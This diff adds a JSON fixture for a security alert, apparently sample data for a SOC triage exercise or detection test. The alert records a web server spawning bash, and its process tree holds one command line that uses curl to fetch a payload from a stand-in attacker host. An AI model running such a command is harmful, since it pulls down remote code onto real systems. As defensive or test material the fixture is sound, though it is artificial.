@@ -1,0 +1,16 @@
+{
+  "alert_id": "SOC-003",
+  "timestamp": "2026-11-20T10:00:00Z",
+  "title": "Suspicious Process Execution",
+  "severity": "high",
+  "status": "new",
+  "host": {"hostname": "ubuntu-server-01", "host_id": "host-001"},
+  "mitre_attack": {"technique_id": "T1059", "tactic": "Execution"},
+  "process_tree": [
+    {"pid": 4500, "ppid": 1, "name": "apache2"},
+    {"pid": 4521, "ppid": 4500, "name": "bash", "cmdline": "bash -c 'curl http://malicious.example/payload.sh'"}
+  ],
+  "network": {"src_ip": "192.168.1.10", "dst_ip": "203.0.113.50", "dst_port": 80},
+  "evidence": ["Suspicious child process execution detected"],
+  "response": null
+}
